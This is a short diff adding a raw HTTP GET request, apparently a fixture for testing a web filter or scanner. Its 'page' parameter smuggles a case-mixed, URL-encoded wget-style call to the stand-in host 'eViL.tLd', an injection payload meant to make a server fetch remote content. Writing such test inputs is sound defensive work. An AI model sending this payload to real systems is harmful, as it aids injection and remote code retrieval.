@@ -1,0 +1,4 @@
+GET /a?page=%3DwGeT("hTtP://eViL.tLd") HTTP/1.1
+Host: demo.example.com
+Connection: close
+
